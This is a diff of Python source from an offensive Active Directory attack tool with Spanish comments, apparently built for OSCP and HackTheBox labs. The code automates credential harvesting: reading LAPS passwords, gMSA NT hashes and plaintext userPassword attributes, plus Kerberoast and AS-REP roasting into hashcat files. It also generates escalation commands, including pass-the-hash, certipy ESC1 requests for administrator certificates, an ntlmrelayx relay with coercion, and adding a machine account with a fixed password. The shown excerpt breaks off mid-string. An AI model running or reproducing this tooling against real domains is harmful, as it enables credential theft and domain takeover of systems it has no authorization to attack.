+                             "arriba), averigua QUIÉN tiene el derecho ReadLAPSPassword y apodérate de él")
+                if _add_once(res, "info", _laps_txt, "laps-deployed", seen):
+                    res["next"].append(
+                        f"nxc ldap {ip} {shown_auth} -M laps   # reintenta la lectura de LAPS con ESTA credencial; "
+                        f"si no devuelve nada, en BloodHound marca {laps_comps[0]} y mira 'Inbound Object Control' "
+                        "→ quién tiene ReadLAPSPassword/AllExtendedRights (ese principal lee la contraseña) — solo lectura")
+        # PSO/FGPP (Fine-Grained Password Policy): política de contraseñas POR GRUPO/USUARIO,
+        # que puede ser MÁS LAXA que la del dominio entero (--pass-pol de arriba) — p. ej. una
+        # cuenta de servicio con una FGPP sin complejidad aunque el dominio sí la exija. Ya no
+        # es un módulo ('-M pso' está retirado — "[REMOVED] This module moved to the core
+        # option --pso", confirmado en el código fuente real de nxc, nxc/modules/pso.py), es
+        # un flag nativo (nxc/protocols/ldap/proto_args.py: '--pso', store_true). Formato de
+        # salida confirmado en nxc/protocols/ldap.py (método pso()).
+        rc, psoout = _run_capture_retry([nxc, "ldap", ip] + A() + ["--pso"], timeout=90, quiet=True)
+        pso_objs = re.search(r"(\d+) PSO Objects? found", psoout or "")
+        _step(res, f"{nxc} ldap {ip} {shown_auth} --pso", bool(pso_objs), mask(psoout),
+              note="políticas de contraseña granulares (FGPP): pueden ser más laxas que la del dominio para ciertos usuarios/grupos")
+        if pso_objs and int(pso_objs.group(1)) > 0:
+            _add_once(res, "media",
+                      f"AD (cred {u}): {pso_objs.group(1)} política(s) de contraseña granular (FGPP/PSO) — "
+                      "revisa la salida cruda del paso '--pso': puede ser más laxa que la política del "
+                      "dominio para la cuenta/grupo al que se aplica",
+                      "PSO", seen)
+        # Hosts con un SO obsoleto (XP/Vista/7/8/8.1/Server 2003/2008/2012, sin parches desde
+        # hace años) — objetivo de movimiento lateral directo si alguno sigue vivo en la red.
+        # Formato de salida confirmado en el código fuente real de nxc (nxc/modules/
+        # obsolete.py): 'N Obsolete hosts...' + una línea 'host (ip) : SO [pwd-last-set:
+        # fecha]' por equipo, o 'No Obsolete Hosts Identified' si ninguno.
+        rc, obsout = _run_capture_retry([nxc, "ldap", ip] + A() + ["-M", "obsolete"], timeout=120, quiet=True)
+        # Sin anclar a ^/$: nxc antepone 'PROTO ip puerto host ' a cada línea — \S+ ya no
+        # puede cruzar ese prefijo (tiene espacios), así que localiza solo el hostname
+        # pegado al '(' sin necesidad de quitar el prefijo a mano (igual de fiable).
+        obs_hosts = re.findall(r"(\S+) \(([^)]+)\) : (.+?) \[pwd-last-set: [^\]]+\]", obsout or "")
+        _step(res, f"{nxc} ldap {ip} {shown_auth} -M obsolete", bool(obs_hosts), mask(obsout),
+              note="equipos del dominio con un SO Windows obsoleto (XP/Vista/7/8/Server 2003-2012) — sin soporte ni parches desde hace años")
+        if obs_hosts:
+            _add_once(res, "alta",
+                      f"AD (cred {u}): {len(obs_hosts)} equipo(s) con SO obsoleto: "
+                      + ", ".join(f"{h} ({os_})" for h, _ip, os_ in obs_hosts[:10])
+                      + (" …" if len(obs_hosts) > 10 else ""),
+                      "SO obsoleto", seen)
+        # Auditoría de ACLs abusables (mini-BloodHound de una pregunta): ¿esta credencial
+        # tiene una ruta DIRECTA a Domain Admin por una ACL mal puesta (GenericAll sobre
+        # Domain Admins, DCSync sobre el dominio…) sin montar BloodHound/Neo4j? Necesita el
+        # dominio para el DN raíz y para los comandos de abuso (bloodyAD). Ver _surface_acl_abuse.
+        if domain:
+            _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain,
+                               ",".join(f"dc={p}" for p in domain.split(".")),
+                               A(), shown_auth, seen)
+    # get-desc-users: contraseñas filtradas en el campo "description" de las cuentas
+    # (fallo de higiene clásico en AD). fp_ldap ya lo ejecuta, pero SOLO tras un bind
+    # anónimo — si el anónimo está deshabilitado (lo normal en un AD mínimamente
+    # endurecido) y el operador pasa -u/-p, este chequeo nunca llegaba a correr. Mismo
+    # regex genérico que el spider de contenido (_SPIDER_SECRET_REGEX) sobre el output
+    # crudo, por la misma razón que en fp_ldap: no hay formato de salida documentado.
+    rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["-M", "get-desc-users"], timeout=90, quiet=True)
+    desc_hit = bool(re.search(_SPIDER_SECRET_REGEX, out or "", re.I))
+    _step(res, f"{nxc} ldap {ip} {shown_auth} -M get-desc-users", desc_hit, mask(out),
+          note="busca contraseñas en el campo 'description' de las cuentas de usuario (fallo de higiene clásico en AD)")
+    if desc_hit:
+        _ldescc_f = (f"LDAP (cred {u}): la descripción de algún usuario podría contener una contraseña — "
+            "revisa la salida cruda del paso 'get-desc-users'")
+        res["findings"].append(("alta", _ldescc_f))
+        _attach_cmd(res, _ldescc_f, [
+            f"{nxc} ldap {ip} {shown_auth} -M get-desc-users | grep -iE 'pass|pwd|cred|clave'"
+            "   # la contraseña suele estar LITERAL en el campo description; léela y pruébala en otros servicios"])
+    # ── Lote LDAP (OSCP-safe, SOLO LECTURA): atributos filtrados + recon de AD ──
+    # Batched igual que los lotes SMB. Módulos: dump-computers (FQDN+OS de TODOS los
+    # equipos), get-info-users ('info' puede contener contraseñas), get-userPassword /
+    # get-unixUserPassword (atributos con contraseña en claro cuando están mal usados),
+    # subnets (sitios/subnets AD), gpp_privileges (privilegios asignados por GPO con
+    # SIDs resueltos). Solo LECTURA — cada módulo cae limpio si el atributo no existe.
+    if is_dc:
+        _ldap_mods = ("dump-computers", "get-info-users", "get-userPassword",
+                      "get-unixUserPassword", "subnets", "gpp_privileges")
+        rc, _lout = _run_capture_retry([nxc, "ldap", ip] + A() + [a for m in _ldap_mods for a in ("-M", m)],
+                                        timeout=180, quiet=True)
+        _lshown = f"{nxc} ldap {ip} {shown_auth} " + " ".join(f"-M {m}" for m in _ldap_mods)
+        _lper = _nxc_split_by_module(_lout or "", _ldap_mods)
+        _lhit = False
+        _step(res, _lshown, False, mask(_lout),
+              note=f"LDAP (cred {u}) batched: computers/info/userPassword/unixUserPassword/subnets/gpp_privileges — SOLO LECTURA")
+        # dump-computers
+        comps = _parse_dump_computers(_lper["dump-computers"])
+        if comps:
+            _lhit = True
+            _add_once(res, "info",
+                      f"LDAP (cred {u}): {len(comps)} equipo(s) en el dominio (dump-computers): "
+                      + ", ".join(f"{h}" for h, _, _ in comps[:8])
+                      + (" …" if len(comps) > 8 else ""),
+                      "dump-computers", seen)
+        # get-info-users: 'info' puede traer contraseña (fallo de higiene, hermano de --description)
+        info_users = _parse_get_info_users(_lper["get-info-users"])
+        _info_leaks = [(uu, inf) for uu, inf in info_users
+                        if re.search(_SPIDER_SECRET_REGEX, inf, re.I)]
+        if _info_leaks:
+            _lhit = True
+            _add_once(res, "alta",
+                      f"LDAP (cred {u}): {len(_info_leaks)} usuario(s) con 'info' sospechoso (posible "
+                      f"contraseña): " + ", ".join(uu for uu, _ in _info_leaks[:8])
+                      + (" …" if len(_info_leaks) > 8 else ""),
+                      "info_users_leak", seen)
+        # get-userPassword: atributo PLAIN-TEXT (raro pero devastador)
+        up_hits = _parse_get_user_password(_lper["get-userPassword"])
+        for uu, pw in up_hits:
+            _lhit = True
+            _add_once(res, "critica",
+                      f"LDAP (cred {u}): userPassword en TEXTO CLARO vía LDAP — «{uu}:{pw}»",
+                      f"userPassword {uu}", seen)
+        # get-unixUserPassword: atributo RFC 2307bis (interoperabilidad UNIX)
+        uup_hits = _parse_get_unix_user_password(_lper["get-unixUserPassword"])
+        for uu, pw in uup_hits:
+            _lhit = True
+            _add_once(res, "critica",
+                      f"LDAP (cred {u}): unixUserPassword en LDAP — «{uu}:{pw}» (atributo UNIX; "
+                      "probarla también contra SSH/servicios LDAP-integrados)",
+                      f"unixUserPassword {uu}", seen)
+        # subnets
+        sites, snets = _parse_subnets(_lper["subnets"])
+        if sites:
+            _lhit = True
+            _add_once(res, "info",
+                      f"LDAP (cred {u}): AD sites/subnets — {len(sites)} site(s)"
+                      + (f" / {len(snets)} subnet(s): " + ", ".join(snets[:5]) if snets else "")
+                      + (" …" if len(snets) > 5 else ""),
+                      "ad_sites_subnets", seen)
+        # gpp_privileges
+        gp_privs = _parse_gpp_privileges(_lper["gpp_privileges"])
+        _dangerous_privs = {"SeImpersonatePrivilege", "SeAssignPrimaryTokenPrivilege",
+                            "SeBackupPrivilege", "SeRestorePrivilege", "SeDebugPrivilege",
+                            "SeLoadDriverPrivilege", "SeTcbPrivilege",
+                            "SeTakeOwnershipPrivilege", "SeCreateTokenPrivilege"}
+        for priv, trustees in gp_privs:
+            _lhit = True
+            sev = "alta" if priv in _dangerous_privs else "info"
+            _add_once(res, sev,
+                      f"LDAP (cred {u}): GPO asigna '{priv}' a {', '.join(trustees[:5])}"
+                      + (" …" if len(trustees) > 5 else ""),
+                      f"gpp_priv {priv}", seen)
+        res["steps"][-1]["ok"] = _lhit
+    # LAPS: ¿puede ESTA credencial leer la contraseña de administrador local que LAPS
+    # rota automáticamente (atributo ms-Mcs-AdmPwd / msLAPS-Password)? Por diseño solo
+    # debería poder un grupo reducido (el propio LAPS la protege con ACLs dedicadas) —
+    # si cualquier cuenta de dominio puede leerla, LAPS está desplegado pero mal
+    # delegado, y es tan grave como no tener LAPS: da el admin local de la máquina (y a
+    # menudo REUTILIZADO en más de una, si el despliegue no es por máquina). SOLO
+    # LECTURA (atributo LDAP), nxc no escribe nada. Formato de salida confirmado en el
+    # código fuente de nxc (nxc/modules/laps.py): "Computer:<nombre> User:<usuario>
+    # Password:<contraseña>" por cada equipo legible.
+    rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["-M", "laps"], timeout=90, quiet=True)
+    laps_hits = _parse_laps_hits(out)
+    _step(res, f"{nxc} ldap {ip} {shown_auth} -M laps", bool(laps_hits), mask(out),
+          note="LAPS: ¿esta credencial puede leer la contraseña de administrador local que LAPS rota "
+               "automáticamente? Debería poder muy poca gente — SOLO LECTURA (atributo LDAP)")
+    if laps_hits:
+        comps = ", ".join(c for c, _pw in laps_hits[:5])
+        res["findings"].append(("critica",
+            f"LDAP (cred {u}): LAPS legible — {len(laps_hits)} contraseña(s) de administrador local "
+            f"recuperada(s): {comps}{' …' if len(laps_hits) > 5 else ''}"))
+    # gMSA (Group Managed Service Account): si esta credencial está en el grupo autorizado a
+    # leer el managed password (msDS-ManagedPassword) de alguna gMSA, nxc --gmsa devuelve su
+    # hash NT DIRECTAMENTE — no hay nada que crackear (la contraseña la gestiona el KDS, 120-240
+    # chars aleatorios). Esas cuentas suelen ser de servicio con privilegios altos (a veces
+    # delegación o pertenencia a grupos sensibles) → pass-the-hash inmediato. Mismo caso que
+    # LAPS: debería poder leerlo muy poca gente; si lo lee cualquiera, está mal delegado. SOLO
+    # LECTURA (atributo LDAP), nxc no escribe nada. Formato confirmado en nxc
+    # (nxc/protocols/ldap.py): "Account:<cuenta>  NTLM:<hash NT>" por cada gMSA legible.
+    rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["--gmsa"], timeout=90, quiet=True)
+    gmsa_hits = _parse_gmsa_hits(out)
+    _step(res, f"{nxc} ldap {ip} {shown_auth} --gmsa", bool(gmsa_hits), mask(out),
+          note="gMSA: ¿esta credencial puede leer el managed password (hash NT) de alguna gMSA? "
+               "Debería poder muy poca gente — SOLO LECTURA (atributo LDAP); el hash se usa con pass-the-hash")
+    for _gacct, _gnt in gmsa_hits:
+        _gmsa_f = (f"LDAP (cred {u}): gMSA legible — «{_gacct}» → hash NT {_gnt} "
+                   f"(pass-the-hash directo, sin crackear)")
+        res["findings"].append(("critica", _gmsa_f))
+        # La cuenta acaba en '$' (gMSA = cuenta de máquina/servicio): evil-winrm casi siempre
+        # falla ahí (no suelen tener WinRM), así que el paso honesto es pass-the-hash con nxc
+        # smb para ver DÓNDE es admin. Si manda '-d DOMINIO' (es cuenta de dominio, no local).
+        _attach_cmd(res, _gmsa_f, [_loot_reuse_cmd(_gacct, _gnt, ip, is_hash=True, note="hash NT de gMSA")])
+    # Roasting: hashes crackeables offline → el mayor premio de tener UNA credencial de
+    # dominio. Se vuelca a fichero en la carpeta del objetivo, listo para hashcat.
+    # Kerberoast: con impacket-GetUserSPNs en vez de nxc --kerberoasting (mismo pedido
+    # explícito del operador que el AS-REP de más abajo — "que sea con
+    # impacket-getuserspn"). '-request' pide TGS para TODAS las cuentas con SPN del
+    # dominio y las vuelca de una vez (mismo patrón que GetNPUsers -request para
+    # AS-REP). Fichero renombrado de 'kerb_nxc.txt' a 'kerb.txt' — ya no lo escribe nxc.
+    getuserspns = _impacket_suggest_bin("GetUserSPNs")
+    kerb_outfile = str(base / "kerb.txt") if base else "kerb.txt"
+    if domain:
+        # use_krb (NTLM restringido en el DC, ver _kerberos_fallback): sin '-k' aquí, GetUserSPNs
+        # negocia NTLM por defecto y falla con 'NTLM negotiation failed' — n=0, SIN tocar la
+        # rama de skew, así que se reportaba en silencio como "sin SPNs" (falso negativo real,
+        # visto en vivo contra HTB Voleur). Con '-k', GetUserSPNs pide su propio TGT con la
+        # MISMA contraseña (igual que nxc/-k), sin depender de un 'kinit' aparte.
+        k_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
+        rc, out = _run_capture_retry(
+            [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile],
+            timeout=90, quiet=True)
+        n = _count_roast(out)
+        # rc=None = timeout con salida PARCIAL (sobre el túnel): _count_roast subcuenta y se
+        # reportaba como completo. Se marca para que el operador sepa que debe relanzarlo (#55).
+        _kpart = " (POSIBLEMENTE INCOMPLETO — GetUserSPNs superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
+        k_shown = (f"{getuserspns} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
+                   + ("-hashes *** " if is_hash else "")
+                   + ("-k " if use_krb else "")
+                   + f"-request -dc-ip {ip} -outputfile {kerb_outfile}")
+        _step(res, k_shown, n > 0 and rc is not None, mask(out),
+              note="Kerberoast (cuentas con SPN): TGS para TODAS las cuentas con SPN del dominio — "
+                   "vuelca hashes crackeables con hashcat/john" + (" — CORTADO por timeout" if rc is None else ""))
+        if n:
+            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de Kerberoast (cuentas con SPN) → {kerb_outfile} (crackear con hashcat){_kpart}"))
+        elif _KRB_SKEW_RE.search(out or ""):
+            res["findings"].append(("media",
+                f"LDAP (cred {u}): Kerberoast (GetUserSPNs) NO CONCLUYENTE — reloj local desincronizado "
+                "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas con SPN: "
+                "sincroniza el reloj y repite, no lo des por limpio."))
+            res["next"].append(f"sudo ntpdate {ip} && {k_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+    else:
+        res["next"].append(
+            f"{getuserspns} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {kerb_outfile}   "
+            "# Kerberoast (todas las cuentas con SPN) — dominio aún no confirmado en este punto, "
+            "sustituye DOMINIO")
+    # AS-REP roast: con impacket-GetNPUsers en vez de nxc --asreproast (pedido explícito
+    # del operador, tras revisar un run real: el .txt salía bien con nxc, pero prefiere
+    # la herramienta de referencia del propio ataque). '-request' le pide al DC por LDAP
+    # TODAS las cuentas con DONT_REQ_PREAUTH y las vuelca de una vez — a diferencia del
+    # GetNPUsers -no-pass/-usersfile de más arriba (sin credenciales, limitado a adivinar
+    # nombres de una wordlist), esta vía AUTENTICADA no depende de haber acertado antes
+    # ningún nombre de cuenta: encuentra TODAS las roasteables del dominio, conocidas o
+    # no. Fichero de salida renombrado de 'asrep_nxc.txt' a 'asrep.txt' — ya no lo
+    # escribe nxc, así que el sufijo quedaba mal puesto.
+    getnpusers = _impacket_suggest_bin("GetNPUsers")
+    asrep_outfile = str(base / "asrep.txt") if base else "asrep.txt"
+    if domain:
+        # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba.
+        g_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
+        rc, out = _run_capture_retry(
+            [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile],
+            timeout=90, quiet=True)
+        n = _count_roast(out)
+        _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
+        g_shown = (f"{getnpusers} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
+                   + ("-hashes *** " if is_hash else "")
+                   + ("-k " if use_krb else "")
+                   + f"-request -dc-ip {ip} -outputfile {asrep_outfile}")
+        _step(res, g_shown, n > 0 and rc is not None, mask(out),
+              note="AS-REP (cuentas sin preauth): consulta LDAP directa por TODAS las roasteables del "
+                   "dominio (no depende de wordlist) — vuelca hashes crackeables con hashcat/john" + (" — CORTADO por timeout" if rc is None else ""))
+        if n:
+            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de AS-REP (cuentas sin preauth) → {asrep_outfile} (crackear con hashcat){_gpart}"))
+        elif _KRB_SKEW_RE.search(out or ""):
+            res["findings"].append(("media",
+                f"LDAP (cred {u}): AS-REP roast (GetNPUsers) NO CONCLUYENTE — reloj local desincronizado "
+                "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas sin preauth: "
+                "sincroniza el reloj y repite, no lo des por limpio."))
+            res["next"].append(f"sudo ntpdate {ip} && {g_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+    else:
+        res["next"].append(
+            f"{getnpusers} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {asrep_outfile}   "
+            "# AS-REP roast autenticado (todas las cuentas sin preauth, no depende de wordlist) — "
+            "dominio aún no confirmado en este punto, sustituye DOMINIO")
+    # AD CS (Certipy): SOLO LECTURA — 'certipy find -vulnerable' enumera CAs y
+    # plantillas de certificados vía LDAP con la MISMA credencial que acaba de
+    # validarse, marcando plantillas ESC1-8 (ataque de escalada MÁS corto a Domain
+    # Admin cuando hay AD CS mal configurado). No escribe nada en el AD. El paso
+    # siguiente si encuentra algo vulnerable ('certipy req'/'certipy shadow' — pedir
+    # o fabricar un certificado) SÍ es una escalada activa, igual de cualitativa que
+    # el volcado de NTDS (un paso activo/destructivo): palantir NUNCA lo encadena
+    # solo, queda como sugerencia manual en 'next' con el nombre real de CA/plantilla
+    # a rellenar de la salida de 'certipy find'.
+    certipy = certipy_bin()
+    # certipy usa '-hashes' para pass-the-hash, NO '-H' (ese es nxc/evil-winrm). shown_sec
+    # (definido arriba para los comandos nxc de esta misma función) trae '-H', así que para
+    # las SUGERENCIAS de certipy hay que mostrar '-hashes' — si no, el operador copia
+    # 'certipy find -u X -H <hash>' y falla (reportado en vivo: certipy ya no acepta -H).
+    # El comando que palantir EJECUTA (auth_c, abajo) ya usaba '-hashes' bien; el bug era
+    # solo lo que se ENSEÑA en next[]. _sec_disp(secret, True) para hash respeta
+    # SHOW_SECRETS/--hide-secrets igual que el resto.
+    certipy_shown_sec = ("-hashes " + _sec_disp(secret, True)) if is_hash else ("-p " + _sec_disp(secret))
+    if certipy and domain:
+        # pass-the-hash: certipy quiere el formato '[LM]:NT'. Se EJECUTABA '-hashes <NT>'
+        # SIN los dos puntos (visto en vivo en fluffy.htb/commands.log) mientras que lo que
+        # se MUESTRA ya llevaba ':' (vía _sec_disp) — certipy 5.x tolera el NT pelado, pero el
+        # desajuste ejecutado≠mostrado confunde y no es portable. Se alinea con lo mostrado
+        # (':{NT}', LM vacío) para que copiar-pegar y lo ejecutado coincidan.
+        auth_c = ["-hashes", f":{secret}"] if is_hash else ["-p", secret or ""]
+        if use_krb:
+            # Sin '-target' (el FQDN del DC), certipy no sabe qué SPN pedir para el TGS y
+            # prueba a construirlo a partir de '-dc-ip' (una IP, no un principal válido) —
+            # el propio certipy avisa ("Target name (-target) not specified and Kerberos
+            # authentication is used. This might fail") y falla con
+            # KDC_ERR_S_PRINCIPAL_UNKNOWN ("Server not found in Kerberos database"),
+            # aunque la MISMA credencial ya esté confirmada válida por Kerberos en LDAP/SMB
+            # (operator-reported en vivo, HTB Cicada). Con dc_host (FQDN ya capturado antes
+            # en el run) certipy arma el SPN correcto.
+            auth_c = auth_c + ["-k"] + (["-target", dc_host] if dc_host else [])
+        # OJO: a diferencia de nxc, certipy no admite la contraseña por fichero — va
+        # literal en el argv mientras el proceso corre (visible por ps aux/
+        # /proc/<pid>/cmdline durante esos segundos), inevitable con la interfaz de
+        # certipy. Sale en claro por defecto en lo que queda GUARDADO
+        # (informe/commands.log), enmascarable con --hide-secrets.
+        # -ns {ip}: el host de la CA puede no resolver por el DNS del atacante — apuntar al
+        # DC (que suele ser el DNS de AD) hace que certipy resuelva el nombre de la CA. Si la
+        # CA fuerza channel binding/LDAPS y la consulta falla, se reintenta A MANO con
+        # '-ldap-scheme ldap'/'-ldap-channel-binding' (no lo cambiamos aquí para no romper el
+        # caso común). Sigue siendo SOLO LECTURA.
+        # OJO: certipy 'find' NO tiene flag -silent (certipy v4/v5: 'error: unrecognized
+        # arguments: -silent' → el enum AD CS entero fallaba, visto en vivo en tombwatcher).
+        # -stdout ya imprime el resultado a stdout sin escribir ficheros; no hace falta más.
+        rc, out = _run_capture_retry(
+            [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
+            ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout"], timeout=120, quiet=True)
+        cshown = (f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec}"
+                  f"{' -k' if use_krb else ''}"
+                  f"{' -target ' + shlex.quote(dc_host) if (use_krb and dc_host) else ''}"
+                  f" -dc-ip {ip} -ns {ip} -vulnerable -stdout")
+        _cert_find_failed = _certipy_find_failed(out)
+        _step(res, cshown, rc == 0 and not _cert_find_failed, mask(out),
+              note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
+        if _cert_find_failed:
+            # Ver _certipy_find_failed: certipy sale con rc==0 aun sin haber enumerado NADA
+            # (p.ej. fallo de Kerberos/LDAP/RPC a medio camino) — sin este aviso, "sin ESC"
+            # se confunde con "revisado y limpio" cuando en realidad no se llegó a mirar.
+            _cert_fail_f = ("AD CS: 'certipy find' no llegó a enumerar NADA (falló Kerberos/"
+                            "LDAP/RPC a medio camino — revisa la salida cruda del paso); esto "
+                            "NO significa que no haya plantillas vulnerables, solo que no se "
+                            "pudieron comprobar. Repite a mano con '-debug' para ver la causa.")
+            if not any(t == _cert_fail_f for _s, t in res["findings"]):
+                res["findings"].append(("media", _cert_fail_f))
+        # G1: saca los nombres REALES de CA/plantilla de la salida para rellenar el 'certipy
+        # req' en vez de placeholders (si no los hay, cae a CA_NAME/TEMPLATE con aviso).
+        _pcf = _parse_certipy_find(out)
+        escs = _pcf["escs"]
+        _ca0 = shlex.quote(_pcf["cas"][0]) if _pcf["cas"] else "CA_NAME"
+        _tpl0 = shlex.quote(_pcf["templates"][0]) if _pcf["templates"] else "TEMPLATE"
+        _got_names = bool(_pcf["cas"] and _pcf["templates"])
+        _sub_note = ("" if _got_names
+                     else " — sustituye CA_NAME/TEMPLATE por los nombres reales de la salida de 'certipy find'")
+        # NetBIOS del dominio (para -on-behalf-of 'NETBIOS\user' de ESC2/ESC3/ESC15): se aproxima
+        # con la 1ª etiqueta DNS en mayúsculas; el operador lo ajusta si el NetBIOS real difiere.
+        _nb = (domain.split(".")[0] or domain).upper()
+        # ESC8 es una propiedad de la CA (Web Enrollment habilitado por HTTP), NO de una
+        # plantilla — certipy la marca aunque CERO plantillas sean vulnerables (bug real,
+        # operator-reported en vivo, HTB Cicada: 33 plantillas, ninguna ESC1-7/9/11/13/15/16,
+        # pero la CA SÍ traía '[!] Vulnerabilities: ESC8 : Web Enrollment is enabled over
+        # HTTP.'). Tratarla igual que el resto de 'escs' generaba un 'certipy req -template "
+        # TEMPLATE' sin plantilla real que pedir (con _pcf['templates'] vacío, ni siquiera el
+        # placeholder era sustituible) — el operador tuvo que repetir el enum a mano y
+        # descubrir ESC8 él mismo. Se separa del resto (que SÍ son de plantilla) y se da el
+        # camino real: relay NTLM contra /certsrv (mismo texto que el hallazgo gemelo de
+        # enum_ca anónimo, unas fases antes, para que no se duplique si ambos lo detectan).
+        _tmpl_escs = [e for e in escs if e != "ESC8"]
+        if "ESC8" in escs:
+            _esc8_f = ("SMB: AD CS presente y Web Enrollment por HTTP (ESC8) habilitado — relay NTLM contra "
+                       "la URL /certsrv emite certificados a nombre de la cuenta coerced. Vía estándar: "
+                       "'ntlmrelayx -t http://<CA>/certsrv/certfnsh.asp --adcs' + coerción (spooler/petitpotam)")
+            if not any(t == _esc8_f for _s, t in res["findings"]):
+                res["findings"].append(("critica", _esc8_f))
+        if _tmpl_escs:
+            _adcs_crit = (
+                f"AD CS: plantilla(s) vulnerable(s) {', '.join(_tmpl_escs)} — revisa la salida cruda de 'certipy "
+                "find'; 'certipy req' pide el certificado de la plantilla afectada (paso MANUAL, no se encadena solo)")
+            res["findings"].append(("critica", _adcs_crit))
+            # G1+G2: el paso CONCRETO que explota ESTE hallazgo (certipy req con los nombres
+            # reales → certipy auth con el .pfx emitido), vinculado con _attach_cmd para que
+            # quick_wins muestre ESTA cadena y no los primeros-N genéricos del pool LDAP.
+            # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
+            # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
+            # para el resto pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
+            _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tpl0, _tmpl_escs, ip, _sub_note)
+            _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
+            # N8: el UnPAC de 'certipy auth' a veces falla (reloj/KDC parcheado) → damos la
+            # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
+            # (no en quick_wins: el camino primario sigue siendo el par req/auth de arriba).
+            res["next"].append(_pkinit_fb)
+            # Fluffy (en vivo): 'certipy req' reventó con 'Failed to get DCE RPC connection' /
+            # 'No route to host' (errno 113) / 'NETBIOS ... timed out'. Es un fallo de RED del
+            # túnel, NO de certipy ni de la cadena: 'req' usa RPC (named pipe 445 → fallback al
+            # endpoint mapper 135 + puerto dinámico) y ninguna de las dos llegaba. Verificado
+            # contra el código de certipy v5 (lib/rpc.py): '-dynamic-endpoint' solo INVIERTE el
+            # orden (sigue pasando por 135) y '-dcom' TAMBIÉN usa 135 — ningún flag esquiva el
+            # problema; el arreglo es de red. '-web' no vale aquí si Web Enrollment está apagado.
+            res["next"].append(
+                f"# si 'certipy req' falla con 'Failed to get DCE RPC connection' / 'No route to host' "
+                f"(errno 113) / 'NETBIOS ... timed out': es de RED (túnel), NO de certipy — ni "
+                f"'-dynamic-endpoint' ni '-dcom' lo esquivan (ambos pasan por el 135). Arréglalo a nivel "
+                f"de red: 1) reconecta la VPN y confirma IP/puertos vivos: 'nmap -Pn -p135,445,593 {ip}'; "
+                f"2) /etc/hosts: '{ip} dc01.{domain} {domain}' (ajusta el hostname del DC); 3) fuerza IPs "
+                f"añadiendo '-target-ip {ip}' al 'certipy req' (y '-ns {ip} -dns-tcp' para DNS vía el DC); "
+                f"4) por proxychains, deja el named-pipe por defecto (NO '-dynamic-endpoint'). Comprueba "
+                f"también 'certipy -v' >= 5.0.0 (ESC13-16 son nativos de ly4k desde v5.0.0; "
+                f"'certipy-ad' de apt/pip YA ES certipy de ly4k, no un fork viejo — basta 'apt update')")
+            # G5: variante -json/-enabled/-hide-admins para revisar a mano ESCs que el filtro
+            # -vulnerable no marque (menos ruido: solo plantillas habilitadas, sin solo-admin).
+            res["next"].append(
+                f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ns {ip} -enabled "
+                "-hide-admins -json -output adcs   # dump JSON (adcs_Certipy.json) de plantillas HABILITADAS "
+                "ocultando solo-admin — revisa ESCs que -vulnerable no marque (paso MANUAL)")
+            # ESC1 + MachineAccountQuota>0: certipy find NO dice a qué grupo está
+            # restringida la inscripción de la plantilla (palantir solo extrae el nombre
+            # ESCx de la salida, no la ACL de enrollment) — si el 'certipy req' de arriba
+            # falla con CERTSRV_E_TEMPLATE_DENIED, es la causa típica (p.ej. plantilla
+            # restringida a Domain Computers y esta cuenta no es un equipo). Con MAQ>0 ya
+            # confirmado arriba, cualquier cuenta de dominio puede crearse una cuenta de
+            # equipo propia y pedir el certificado CON ESA cuenta en su lugar. El -sid hace
+            # falta en DCs parcheados (strong certificate mapping / CVE-2022-26931): sin
+            # él, 'certipy auth' puede fallar aunque el certificado se haya emitido bien.
+            # La cuenta de equipo creada así NO la puede borrar quien la creó (solo
+            # deshabilitarla) hasta tener privilegio suficiente — confirmado contra NetSPI
+            # y The Hacker Recipes, no asumido.
+            if "ESC1" in escs and maq_f and maq_f[0] == "alta":
+                pc = "PCAUDIT"
+                pc_pass = "Passw0rd123!"
+                res["next"].append(
+                    f"nxc smb {ip} {shown_auth} -M add-computer -o NAME='{pc}' PASSWORD='{pc_pass}'   "
+                    f"# si el 'certipy req' de arriba (ESC1) da CERTSRV_E_TEMPLATE_DENIED: la plantilla "
+                    "probablemente solo admite inscribirse a Domain Computers. MachineAccountQuota>0 ya "
+                    "confirmado arriba — crea una cuenta de equipo propia (entra sola en Domain "
+                    "Computers) y pide el certificado CON ELLA: 'certipy req -u "
